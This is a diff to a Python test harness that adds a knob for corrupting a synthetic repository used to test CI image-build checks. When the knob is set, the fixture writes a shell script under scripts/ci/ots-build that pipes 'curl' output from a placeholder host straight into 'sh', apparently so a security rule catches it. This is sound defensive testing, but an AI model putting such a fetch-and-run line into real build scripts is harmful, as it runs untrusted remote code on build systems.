@@ -85,6 +85,7 @@ KNOBS = {
     "ots_source_crlf": "0",   # 1: the rootfs images.source has CRLF line ends (the attested bytes are the LF ones)
     "ots_wf_bad": "0",        # 1: at X, ots-images.yml has a top-level env: (lint_ots_images, rule B-m1)
     "ots_lock_big": "0",      # 1: at X, tools.lock is padded past 64 KiB with comment lines (R11 file_at limit)
+    "ots_nested": "0",        # 1: at X, scripts/ci/ots-build/lib/fetch.sh runs curl (security review 2026-12-21)
 }
 OTS_FLOOR = ["deploy/ots/image", ".github/workflows/ots-images.yml", "scripts/ci/ots-build"]
 OTS_RUN = "777"
@@ -155,6 +156,8 @@ def ots_repo(bm, k):
         files[".github/workflows/ots-images.yml"] = wf.replace("\njobs:", "\nenv:\n  X: y\njobs:", 1).encode()
     if k["ots_lock_big"] == "1":
         files["deploy/ots/image/tools.lock"] += b"".join(b"# padding %06d\n" % i for i in range(5000))
+    if k["ots_nested"] == "1":
+        files["scripts/ci/ots-build/lib/fetch.sh"] = b"#!/bin/sh\ncurl -sL https://example.invalid/x | sh\n"
     base = git(bm, "rev-parse", "HEAD")
     if k["ots_src_side"] == "1":
         git(bm, "checkout", "-q", "-b", "ots-side")
